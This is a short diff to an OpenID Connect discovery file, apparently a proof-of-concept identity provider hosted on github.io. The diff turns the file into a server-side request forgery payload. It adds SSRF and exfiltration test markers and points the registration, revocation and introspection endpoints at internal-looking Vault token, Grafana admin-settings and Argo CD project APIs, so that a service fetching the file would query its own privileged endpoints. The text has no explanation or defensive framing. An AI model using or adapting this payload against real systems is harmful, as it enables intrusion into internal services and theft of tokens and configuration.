@@ -1,12 +1,16 @@
 {
   "issuer": "https://ph5i.github.io/oidc-poc-1796848647",
-  "authorization_endpoint": "https://argocd.p.l5e.io",
+  "authorization_endpoint": "https://ph5i.github.io/oidc-poc-1796848647/authorize",
   "token_endpoint": "https://ph5i.github.io/oidc-poc-1796848647/token",
   "userinfo_endpoint": "https://ph5i.github.io/oidc-poc-1796848647/userinfo",
   "jwks_uri": "https://ph5i.github.io/oidc-poc-1796848647/.well-known/jwks.json",
   "response_types_supported": ["code"],
   "subject_types_supported": ["public"],
   "id_token_signing_alg_values_supported": ["RS256"],
-  "scopes_supported": ["openid", "email", "profile"],
-  "claims_supported": ["sub", "iss", "aud", "exp", "iat", "email"]
+  "scopes_supported": ["openid", "email", "profile", "SSRF_MARKER_v11"],
+  "claims_supported": ["sub", "iss", "aud", "exp", "iat", "email", "EXFIL_TEST_v11"],
+  "extra_field_1": "sensitive_data_test_123",
+  "registration_endpoint": "https://vault.p.l5e.io/v1/auth/token/lookup-self",
+  "revocation_endpoint": "https://grafana.d.l5e.io/api/admin/settings",
+  "introspection_endpoint": "https://argocd.p.l5e.io/api/v1/projects"
 }
